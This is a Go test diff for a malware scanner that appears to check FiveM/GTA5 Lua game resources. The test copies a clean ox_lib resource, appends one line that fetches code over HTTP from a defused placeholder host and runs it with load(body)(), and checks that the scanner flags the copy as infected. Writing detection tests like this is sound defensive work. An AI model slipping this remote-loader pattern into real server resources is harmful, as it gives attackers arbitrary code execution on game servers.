@@ -3,6 +3,7 @@ package engine
 import (
 	"os"
 	"path/filepath"
+	"strings"
 	"testing"
 
 	"latch/rules"
@@ -76,5 +77,58 @@ end, 'GET')
 	vs := scanFor(t, dir).Verdicts
 	if len(vs) != 1 || vs[0].Level != "likely" || vs[0].Resource != "free_cardealer" {
 		t.Fatalf("got %+v", vs)
+	}
+}
+
+// Eine bekannte Ressource, bei der eine einzige Datei vom Original abweicht und genau
+// dort ein Nachlader sitzt: der klassische Fall einer nachträglich infizierten Ressource.
+func TestVerdictInfectedOriginal(t *testing.T) {
+	src := "../../testdata/corpus/clean/ox_lib"
+	dir := t.TempDir()
+	dst := filepath.Join(dir, "ox_lib")
+	err := filepath.WalkDir(src, func(p string, d os.DirEntry, err error) error {
+		if err != nil {
+			return err
+		}
+		rel, _ := filepath.Rel(src, p)
+		if d.IsDir() {
+			return os.MkdirAll(filepath.Join(dst, rel), 0o755)
+		}
+		data, err := os.ReadFile(p)
+		if err != nil {
+			return err
+		}
+		return os.WriteFile(filepath.Join(dst, rel), data, 0o644)
+	})
+	if err != nil {
+		t.Fatal(err)
+	}
+	os.WriteFile(filepath.Join(dst, "fxmanifest.lua"), []byte("fx_version 'cerulean'\ngame 'gta5'\nserver_script 'resource/version/server.lua'\n"), 0o644)
+	// unverändert: keine Einstufung
+	for _, v := range scanFor(t, dir).Verdicts {
+		if v.Level != "suspicious" {
+			t.Fatalf("clean copy rated %s: %+v", v.Level, v)
+		}
+	}
+	target := filepath.Join(dst, "resource", "version", "server.lua")
+	f, err := os.OpenFile(target, os.O_APPEND|os.O_WRONLY, 0o644)
+	if err != nil {
+		t.Fatal(err)
+	}
+	// TESTPROBE, entschärft: example.invalid ist nicht auflösbar.
+	f.WriteString("\nPerformHttpRequest('https://example.invalid/api', function(c, body) if c == 200 and body then load(body)() end end, 'GET')\n")
+	f.Close()
+	vs := scanFor(t, dir).Verdicts
+	if len(vs) != 1 || vs[0].Level != "confirmed" {
+		t.Fatalf("got %+v", vs)
+	}
+	found := false
+	for _, s := range vs[0].Signals {
+		if strings.Contains(s.Text, "differs from the original ox_lib") {
+			found = true
+		}
+	}
+	if !found {
+		t.Fatalf("no original signal: %+v", vs[0].Signals)
 	}
 }
